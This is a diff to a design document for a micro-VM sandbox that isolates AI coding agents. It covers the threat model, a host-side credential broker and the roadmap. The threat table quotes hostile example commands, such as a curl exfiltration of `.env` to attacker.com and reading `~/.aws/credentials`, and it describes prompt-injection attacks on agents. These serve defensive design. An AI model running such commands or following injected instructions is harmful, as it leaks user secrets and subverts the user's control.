@@ -23,28 +23,32 @@ To keep initial engineering focused on rock-solid runtime containment, features 
 | **Core MVP** | **Git Filesystem Isolation** | `--git=read-only`, `--git=local-only` and `--git=unrestricted` enforced via mount permissions and credential withholding. |
 | **Core MVP** | **Global Config Awareness** | Sandbox boundary rules injected into the isolated guest home config (`~/.claude/CLAUDE.md`) rather than dirtying `/workspace`. |
 | **Core MVP** | **Decoupled Image Manager** | Local caching and checksum verification (`internal/image`) for Alpine kernel and rootfs assets. |
-| **Nice-to-Have** | **Host-Side API Key Injection** | Proxy-level header swapping so real LLM API keys never enter the VM environment. |
-| **Nice-to-Have** | **Post-Session Agentic Audit** | `.gitignore`-aware SHA-256 diffing + tool-disabled LLM security review (`--no-audit` / `Ctrl+C` interruptible). |
-| **Nice-to-Have** | **Custom Minimal PID 1 `/init`** | Replacing standard Alpine init with a dedicated static Go `/init` binary for sub-300ms boot optimization. |
-| **Nice-to-Have** | **Multi-Platform Drivers** | Linux (`KVM/Firecracker`) and Windows (`Hyper-V/WSL2`) driver implementations. |
+| **Nice-to-Have** | **Host-Side Credential Gateway** | Host L7 gateway (`*_BASE_URL`) injecting real API keys / OAuth tokens on the host and stripping refresh tokens from the VM (Phase 6). |
+| **Nice-to-Have** | **Post-Session Agentic Audit** | `.gitignore`-aware SHA-256 diffing + tool-disabled LLM security review (`--no-audit` / `Ctrl+C` interruptible, Phase 7). |
+| **Nice-to-Have** | **Custom Minimal PID 1 `/init`** | Dedicated static Go `/init` binary for sub-300ms boot optimization (Implemented in Phase 1). |
+| **Nice-to-Have** | **Multi-Platform Drivers** | Linux (`KVM/Firecracker`) and Windows (`Hyper-V/WSL2`) driver implementations (Phase 8). |
 
 ## 2. Threat Model & Security Boundaries
 
 ### 2.1 Assets to Protect
 
-1. **Host Credentials:** `~/.ssh`, `~/.aws`, `~/.gnupg`, `~/.config`, host Keychain, ambient environment variables, browser cookies and session state.
+1. **Host-Only Credentials (Never Needed by Guest):** `~/.ssh`, `~/.aws`, `~/.gnupg`, `~/.config`, host Keychain items unrelated to the active agent, ambient shell environment variables, browser cookies and host session state.
 
-2. **Host OS Integrity:** Host shell configuration files (`~/.zshrc`, `~/.bashrc`), launch daemons (`~/Library/LaunchAgents`), system binaries.
+2. **Active Agent Session Credentials (Required by Guest Agent to Operate):** LLM API keys (`ANTHROPIC_API_KEY`, `OPENAI_API_KEY`, `GEMINI_API_KEY`, `OPENCODE_API_KEY`) and forwarded agent OAuth sessions (e.g. Claude Code `claudeAiOauth` access and refresh tokens). Unlike host-only credentials, the sandboxed agent must be able to authenticate requests with these credentials during the session, creating a distinct threat boundary between *allowing the agent to call the LLM* and *preventing untrusted guest processes from stealing the raw long-lived secret*.
 
-3. **Neighboring Filesystem Data:** Unrelated projects, personal documents and sensitive source code outside the active working directory.
+3. **Host OS Integrity:** Host shell configuration files (`~/.zshrc`, `~/.bashrc`), launch daemons (`~/Library/LaunchAgents`), system binaries.
 
-4. **Remote Git Repositories:** Code integrity on remote repositories (preventing unauthorized `git push` or malicious commits pushed upstream).
+4. **Neighboring Filesystem Data:** Unrelated projects, personal documents and sensitive source code outside the active working directory.
+
+5. **Remote Git Repositories & Connected SaaS Accounts:** Code integrity on remote repositories (preventing unauthorized `git push`) and third-party SaaS workspaces linked to the user's agent account (e.g. `claude.ai` Slack, Jira/Atlassian, or Linear connectors).
 
 ### 2.2 Threat Actors & Attack Vectors
 
 - **Indirect Prompt Injection (IPI):** Malicious instructions embedded in untrusted inputs parsed by the agent (e.g. `README.md`, issues, PR descriptions, scraped web pages, dependency package files).
 
 - **Malicious Dependencies (Supply Chain):** Packages installed dynamically by the agent (`npm install`, `pip install`) containing post-install scripts that exfiltrate environment variables or establish persistence.
+
+- **In-Guest Agent Credential Harvesting:** Malicious build scripts, test runners, or prompt-injected shell commands running inside the VM reading raw LLM API keys from `os.Environ()` or forwarded OAuth access/refresh tokens from `~/.claude/.credentials.json`, and exfiltrating them through allowlisted endpoints or terminal output.
 
 - **VirtioFS Mount Symlink Traversal:** Injected prompts or malicious packages creating relative or absolute symlinks inside `/workspace` that resolve to sensitive paths when later accessed on the host.
 
@@ -58,15 +62,16 @@ To keep initial engineering focused on rock-solid runtime containment, features 
 
 | Threat | Attack Scenario | Sandbox Mitigation |
 | :--- | :--- | :--- |
-| **Credential Theft** | Injected prompt commands agent to run `cat ~/.aws/credentials` and post to C2. | **Filesystem Scoping:** Guest VM has zero access to host `~/*` except explicit mounts. |
+| **Host Credential Theft** | Injected prompt commands agent to run `cat ~/.aws/credentials` and post to C2. | **Filesystem Scoping:** Guest VM has zero access to host `~/*` except explicit mounts. |
 | **Host Persistence** | Injected prompt appends backdoor payload to host `~/.zshrc`. | **Host Boundary:** Guest OS disk is isolated; root filesystem changes are ephemeral. |
 | **Config Poisoning** | Malicious repo attempts to supply a local config disabling network boundaries. | **Global Configuration Only:** Local `./.agentbox.yaml` files are ignored in v1. Configs read exclusively from `~/.config/agentbox/config.yaml`. |
 | **Network Exfiltration** | Agent reads repository secrets and executes `curl -X POST -d @.env https://attacker.com`. | **SNI / CONNECT Egress Proxy:** Outbound traffic is routed through a host proxy enforcing domain allowlists without TLS MITM overhead. |
+| **Connected SaaS Abuse** | Injected prompt uses forwarded Claude OAuth login to post secrets to Slack/Jira via `claude.ai` connectors. | **Connector Isolation:** `disableClaudeAiConnectors: true` forced in guest settings + `mcp-proxy.anthropic.com` blocked at host SNI proxy under `--network=agent-only`. |
+| **Agent Credential Theft** | Malicious `npm` postinstall script reads `ANTHROPIC_API_KEY` or `~/.claude/.credentials.json` (`refreshToken`) inside the VM. | **Host-Side Credential Broker *(Phase 6)*:** Guest receives only an ephemeral placeholder token and routes LLM calls via `*_BASE_URL` to a host L7 gateway that injects real headers and holds the OAuth `refreshToken` exclusively on the host. |
 | **Symlink Escape** | Agent creates a symlink in `/workspace` pointing to `../../.ssh` or `/etc/shadow`. | **VirtioFS Containment & Scan:** Separate RO mounts protect `.git` while host-side teardown checks flag symlinks resolving outside `/workspace`. |
 | **Supply Chain Execution** | Agent downloads a compromised package during experimentation. | **Isolated Runtime:** Malicious post-install code executes exclusively inside the guest VM environment. |
 | **Unauthorized Remote Push** | Injected agent executes `git push origin main` containing backdoor payloads. | **Git Hardening:** Separate RO VirtioFS mounts and SSH/Git credential withholding block remote push actions naturally. |
-| **Deferred Host Execution** | Injected agent modifies `./package.json` to include a malicious `pretest` hook. | **Post-Session Agentic Audit *(Nice-to-Have)*:** Spawns a fresh, tool-disabled agent session over `.gitignore`-filtered workspace diffs upon exit. |
-| **LLM Credit / Key Abuse** | Malicious postinstall script reads `ANTHROPIC_API_KEY` from guest env and abuses the whitelisted LLM endpoint. | **Host-Side Key Injection *(Nice-to-Have)*:** Guest receives a dummy key; host proxy injects the real `x-api-key` header on outbound API requests. |
+| **Deferred Host Execution** | Injected agent modifies `./package.json` to include a malicious `pretest` hook. | **Post-Session Agentic Audit *(Phase 7)*:** Spawns a fresh, tool-disabled agent session over `.gitignore`-filtered workspace diffs upon exit. |
 
 ## 3. Architecture & Subsystems
 
@@ -162,7 +167,12 @@ To keep v1 simple and avoid TLS man-in-the-middle (MITM) certificate installatio
   - **Egress denylist (`DefaultBlockedDomains`).** The denylist is checked before the allowlist, both on the `CONNECT` host and on the TLS SNI. A match gets `403` with `X-AgentBox-Block-Reason: Egress domain blocked by policy`. Today it contains `mcp-proxy.anthropic.com`. Per Claude Code's network-config docs, all **claude.ai connector** traffic (Atlassian, Slack, ... on the user's claude.ai account) goes through that host, and the `anthropic.com` allowlist suffix would otherwise let a sandboxed agent reach third-party SaaS with the forwarded login. This host-side block can't be bypassed from the guest, even by a root agent. The guest-side `disableClaudeAiConnectors` override (§4.8) keeps connectors out of `/mcp`.
 - **`--network=offline`**: Completely disables VM network interfaces (`VirtioNet`) for zero-egress offline operations.
 - **`--network=unrestricted`**: Allows unrestricted outbound traffic.
-- **Host-Side API Key Injection *(Nice-to-Have)*:** In a future enhancement, the proxy can inject real `x-api-key` / `Authorization` headers for whitelisted LLM endpoints while passing a placeholder token (`ANTHROPIC_API_KEY=agentbox-proxy-managed`) into the VM, preventing malicious scripts from reading real keys from process memory.
+- **Host-Side Credential Broker & L7 Gateway Injection *(Phase 6)*:**
+  - *Problem:* Unlike host-only secrets (`~/.ssh`, `~/.aws`), agent credentials (`ANTHROPIC_API_KEY`, `OPENAI_API_KEY`, or Claude Code OAuth tokens) must be usable by the agent inside the VM. If raw tokens or long-lived OAuth `refreshToken` blobs are placed directly in the guest environment or filesystem (`~/.claude/.credentials.json`), a malicious `npm` postinstall script or prompt-injected shell command can read and exfiltrate them.
+  - *Solution (No-MITM Host L7 Gateway):* Coding agents natively support base URL overrides (`ANTHROPIC_BASE_URL`, `OPENAI_BASE_URL`, `GEMINI_BASE_URL`) and credential helpers (`apiKeyHelper`). In Phase 6, the guest receives only a per-session ephemeral placeholder token (`abx-session-<random>`) and points its LLM base URL to a dedicated host L7 reverse-proxy listener (`http://host.agentbox.internal:<port>/<provider>`). The host gateway validates the ephemeral token, strips it, injects the real `x-api-key` or `Authorization: Bearer <access_token>` header on the host side, and forwards the request over TLS to the upstream LLM API:
+    - **Zero Raw Secrets in Guest:** Real API keys and long-lived OAuth `refreshToken` secrets never enter guest environment variables, guest memory, or `~/.config/agentbox/agents/<id>` disk mounts.
+    - **Host-Managed OAuth Refresh:** When a short-lived OAuth access token expires, the host gateway refreshes it against the host Keychain transparently, eliminating refresh-token rotation conflicts between host and guest.
+    - **Fallback Ephemeral Delivery:** For agent flows that cannot route through `*_BASE_URL`, long-lived `refreshToken` fields are stripped on the host before boot and short-lived access tokens are delivered via a guest `apiKeyHelper` / volatile in-memory `tmpfs` (`/run/agentbox/creds`, mode `0600`) rather than persisted on VirtioFS disk.
 
 #### 2. Git Hardening Profiles (Multi-Mount & Credential Isolation Model)
 
@@ -347,7 +357,7 @@ The goal is that `agentbox --claude` looks and behaves like host `claude`: alrea
 
 For Claude, `~/.claude.json` is mirrored with the `"*"` wildcard. That file holds state, not commands, and Claude Code adds new dismissal flags with each release (e.g. `hasSeenAutoModeEntryWarning`, which gates the auto-mode opt-in dialog), so an allowlist would keep falling behind. Four keys are excluded: `projects`, `githubRepoPaths` and `mcpServers` (host paths and binaries) and `machineID` (per-machine identity). `~/.claude/settings.json` keeps an explicit allowlist (`model`, `effortLevel`, `modelSettings`, `theme`, `outputStyle`, `alwaysThinkingEnabled`, `permissions`, `statusLine`), because keys like `hooks`, `apiKeyHelper`, `env` and `enabledPlugins` execute or depend on host binaries. `/workspace` is pre-trusted through `defaults`, because the VM is the trust boundary. `statusLine` is mirrored, but its `command` usually points to a host script, so it renders empty until host tooling is available in the guest.
 
-**Accepted risk (Phase 2):** the guest receives the host Claude OAuth session (access and refresh token) and `oauthAccount`. Both can be read by the agent inside the VM. This is in scope of the threat model, which protects the **host machine** (§2) and not the agent's own credentials, and logging in inside the guest would leave an equivalent token there anyway. Refresh-token rotation between host and guest is unverified. Credential hardening for all agents is tracked as a Phase 5 item in `docs/roadmap.md`.
+**Current Baseline (Phase 2/3) vs. Phase 6 Credential Broker:** In Phase 2/3, the guest receives a copy of the host Claude OAuth session (access and refresh token) in `~/.claude/.credentials.json` and passed-through API keys in `env`. While this protects all host-only credentials (`~/.ssh`, `~/.aws`, other Keychain items), a compromised process inside the VM can still read the agent's own token. Phase 6 replaces raw token passthrough with the **Host-Side Credential Broker & L7 Gateway** (§4.4.1) so raw API keys and OAuth `refreshToken` values never enter the guest VM.
 
 #### 2. Declarative Agent Registry (`internal/agent/registry.json`)
 
@@ -508,7 +518,7 @@ Centralizes network, Git and filesystem enforcement into a single boot specifica
 
 ```go
 type HardeningEngine interface {
-    StartEgressProxy(policy NetworkPolicy, allowedDomains []string) (proxyAddr string, cleanup func(), err error)
+    StartEgressProxy(policy NetworkPolicy, allowedDomains, blockedDomains []string) (proxyAddr string, cleanup func(), err error)
     BuildMounts(gitPolicy GitPolicy, workspacePath string, agentMounts []ConfigMapping) ([]MountSpec, error)
     BuildGuestBootSpec(agent AgentProfile, gitPolicy GitPolicy, proxyAddr string) (GuestBootSpec, error)
     VerifyWorkspaceSymlinks(workspacePath string) ([]string, error)
@@ -530,13 +540,14 @@ type HypervisorDriver interface {
 }
 ```
 
-#### 3. Guest Image Manager Interface (`internal/image`)
+#### 3. Guest Image & Agent Toolchain Manager (`internal/image`)
 
-Decouples Alpine kernel/rootfs downloads and caching from the CLI binary updater:
+Decouples base Alpine kernel/rootfs lifecycle and host-matched agent binary provisioning from the CLI binary updater so end users never need local build tools (`make`, `go`, `python3`, `cpio`):
 
 ```go
 type ImageManager interface {
     EnsureDefaultImage(ctx context.Context) (ImageAssets, error)
+    EnsureAgentToolchain(ctx context.Context, agentID string) (toolchainDir string, err error)
     PullImage(ctx context.Context, tag string) error
     VerifyChecksums(assets ImageAssets) error
 }
@@ -548,73 +559,33 @@ type ImageManager interface {
 
 ### 6.4 Installation & Lifecycle Management
 
-`AgentBox` supports three installation channels alongside decoupled CLI and image update commands:
+`AgentBox` supports three installation channels alongside zero-build runtime image/toolchain management and decoupled self-updates:
 
 1. **One-Line Shell Installer:** `curl -fsSL https://raw.githubusercontent.com/dl4sec/agentbox/main/install.sh | bash` (downloads compiled CLI binary and verifies SHA-256 checksums).
 2. **Homebrew Tap:** `brew tap dl4sec/tap && brew install agentbox`.
 3. **Go Toolchain:** `go install github.com/dl4sec/agentbox/cmd/agentbox@latest`.
 
-- **First-Run Image Provisioning (`internal/image`):** Regardless of how the CLI binary was installed (`brew`, `go install` or `curl`), on first execution `AgentBox` automatically fetches and verifies the matching signed Alpine Linux kernel and rootfs image into `~/.cache/agentbox/images/`.
-- **CLI Self-Update (`agentbox update`):** Queries GitHub Releases, validates SHA-256 manifests and performs an atomic `os.Rename` binary swap in-place.
+- **Two-Tier Zero-Build Runtime Provisioning (`internal/image`):**
+  1. **Base VM Image (`vmlinuz` + `initramfs.cpio.gz`):** Built in CI via `guest/build_alpine.sh` per CPU architecture (`linux/arm64` and `linux/amd64`) and attached to GitHub Releases. On first execution (or after `agentbox update`), `internal/image` downloads the matching assets into `~/.cache/agentbox/images/` (`0700`), verifies them against **compile-time pinned SHA-256 digests** embedded directly in the `agentbox` binary via `-ldflags`, and records state in `~/.cache/agentbox/images/manifest.json`. Because the guest OS is always Alpine Linux regardless of host platform, the exact same `vmlinuz` and `initramfs.cpio.gz` assets are shared across macOS (`Virtualization.framework`), Linux (`KVM`), and Windows (`Hyper-V`) hosts.
+  2. **Pure-Go Host-Matched Agent Toolchain Sync (`~/.cache/agentbox/images/toolchain/bin/<id>`):** Before booting an agent (`claude`, `opencode`), `internal/image` queries the host's installed agent version (`<agent> --version`) and compares it against `manifest.json`. When missing or outdated, `internal/image` fetches the matching Linux `musl` package metadata and `.tgz` from `registry.npmjs.org` in pure Go (`net/http`, `archive/tar`, `compress/gzip`), verifies the npm `dist.integrity` (`SHA-512`) / `dist.shasum` digest, and atomically streams only the single target binary (`io.LimitReader`) into the read-only `/opt/agentbox` VirtioFS share (`ReadOnly: true`).
+  3. **Local Developer Build Stamp (`make guest`):** During local repository development, `guest/build_alpine.sh` writes a combined SHA-256 stamp of `guest/build_alpine.sh` + `guest/init/main.go` into `manifest.json` (`"source": "local-dev"`) so staleness is detected automatically when guest code changes.
+- **CLI Self-Update (`agentbox update`):** Queries GitHub Releases, validates SHA-256 manifests, performs an atomic `os.Rename` binary swap in-place, and refreshes the cached base VM image and agent toolchain binaries.
 
-## 7. Incremental Development Strategy & Roadmap
+For the 8-phase development plan and active execution checklist, see [`docs/roadmap.md`](roadmap.md).
 
-Development is structured into **5 dependency-ordered phases** so each milestone produces a working, testable binary without forward dependencies:
-
-```
-Phase 1: Minimal Micro-VM Boot & GuestBootSpec Pipeline
-   │
-   ▼
-Phase 2: Interactive PTY & Declarative Agent Registry
-   │
-   ▼
-Phase 3: Hardening Engine (SNI Egress Proxy, Git Multi-Mount & Global Rules)
-   │
-   ▼
-Phase 4: Global Config Presets & Optional Post-Session Agentic Audit
-   │
-   ▼
-Phase 5: Decoupled Image Manager, Distribution & Multi-Platform Expansion
-```
-
-### Phase 1: Minimal Micro-VM Boot & `GuestBootSpec` Pipeline
-
-- **Goal:** Build the `HypervisorDriver` interface, `vz_darwin.go` bindings and the Alpine Linux kernel + rootfs boot pipeline driven by `GuestBootSpec`.
-- **Artifact:** `agentbox run -- cmd` boots Alpine in `<500ms`, mounts `/workspace` via VirtioFS, executes a command and returns its exact exit code to the host.
-
-### Phase 2: Interactive PTY & Declarative Agent Registry
-
-- **Goal:** Implement `termios` raw TTY passthrough + `SIGWINCH` forwarding (`internal/session`) alongside `internal/agent` (`registry.json` and isolated `~/.config/agentbox/agents/<id>` mounts).
-- **Artifact:** Running `agentbox run --claude` or `agentbox run --opencode` launches an interactive agent session with full terminal rendering, persistent auth/history and zero host home directory exposure.
-
-### Phase 3: Hardening Engine (SNI Proxy, Git Isolation & Global Agent Rules)
-
-- **Goal:** Implement `internal/hardening` containing the host-side SNI/HTTP `CONNECT` egress proxy (`403 X-AgentBox-Block-Reason`), multi-mount `.git` read-only isolation (`--git=read-only` / `local-only`) and post-session symlink escape detection. Inject sandbox awareness rules into the guest's isolated global agent config (`~/.claude/CLAUDE.md`).
-- **Artifact:** Complete runtime containment—the agent knows its boundaries, `/workspace` stays clean of injected rule files and unauthorized pushes or network exfiltration fail cleanly.
-
-### Phase 4: Global Config Presets, VM Resource Sizing & Optional Agentic Diff Evaluator *(Nice-to-Have)*
-
-- **Goal:** Implement `~/.config/agentbox/config.yaml` profile loading (`internal/config`) including customizable micro-VM compute resources (`--cpus`, `--memory` / `cpus`, `memory_mb` for large repo builds and test suites). Build the optional `internal/audit` package (`.gitignore`-aware SHA-256 manifest hashing and tool-disabled `claude` diff evaluation with `--audit` / `--no-audit` flags and `Ctrl+C` cancellation).
-- **Artifact:** End-to-end configurable security and compute resource profiles with optional post-session diff auditing against deferred host execution.
-
-### Phase 5: Decoupled Image Manager, Distribution & Multi-Platform Expansion
-
-- **Goal:** Formalize `internal/image` (automatic first-run image caching and verification), implement `agentbox update`, package Homebrew tap and `install.sh` scripts, and expand `HypervisorDriver` to Linux (`KVM/Firecracker`) and Windows (`Hyper-V/WSL2`).
-- **Artifact:** Production-ready open-source release with cross-platform driver support and seamless installation.
-
-## 8. Inherent Security Limitations & Residual Risks
+## 7. Inherent Security Limitations & Residual Risks
 
 1. **Workspace Code Poisoning (Deferred Host Execution):**
    - *Mechanism:* An agent compromised via indirect prompt injection writes malicious commands into repo files (e.g. `package.json` lifecycle scripts, `Makefile` targets or `.githooks`) that execute later when the developer runs commands on the host.
-   - *Mitigation:* `AgentBox` combines in-band anti-prompt injection rules (injected into the guest's global agent config) with an optional, tool-disabled **Post-Session Agentic Workspace Inspection Engine** (`internal/audit`) and symlink escape scanner.
+   - *Mitigation:* `AgentBox` combines in-band anti-prompt injection rules (injected into the guest's global agent config) with an optional, tool-disabled **Post-Session Agentic Workspace Inspection Engine** (`internal/audit`, Phase 7) and symlink escape scanner.
 
 2. **Workspace Data Destruction:**
    - *Mechanism:* An injected or errant agent executes destructive commands inside `/workspace` (e.g. `rm -rf /workspace/*`).
    - *Mitigation:* Developers should run `AgentBox` on a clean Git branch or filesystem snapshot so destructive changes can be reverted immediately.
 
-3. **Agent Credentials Inside the Guest (Accepted, Phase 2):**
-   - *Mechanism:* The host Claude OAuth session is forwarded into the guest (§4.8), along with any passed-through API keys (`ANTHROPIC_API_KEY`, `CLAUDE_CODE_OAUTH_TOKEN`, `OPENAI_API_KEY`, ...). A prompt-injected agent can read these and send them out through allowlisted agent domains.
-   - *Mitigation:* Out of scope for now. The threat model protects the host machine, and credential hardening for all agents is deferred to Phase 5 (`docs/roadmap.md`).
+3. **In-Guest Agent Credential Exposure (Baseline until Phase 6):**
+   - *Mechanism:* Until the Phase 6 Host-Side Credential Broker (§4.4.1) is implemented, the forwarded Claude OAuth session (`~/.claude/.credentials.json`) and passed-through API keys (`ANTHROPIC_API_KEY`, `OPENAI_API_KEY`, ...) reside inside the guest where a prompt-injected shell command or malicious dependency script can read them and exfiltrate them through allowlisted domains.
+   - *Mitigation:* Phase 3 blocks `mcp-proxy.anthropic.com` under `--network=agent-only` so forwarded OAuth sessions cannot reach connected `claude.ai` SaaS tools (Slack, Jira, etc.). Phase 6 eliminates raw credential exposure in the guest by substituting an ephemeral session token inside the VM and injecting real API keys / OAuth headers at the host L7 gateway.
 
 4. **Hypervisor & Virtual Device Attack Surface:**
    - *Mechanism:* While micro-VMs isolate the guest kernel from the host kernel (reducing attack surface from ~300+ host syscalls to ~20–40 hypervisor exit handlers), theoretical vulnerabilities in Apple `Virtualization.framework`, Virtio device emulation or CPU side-channels remain out of scope for user-space CLI wrappers.
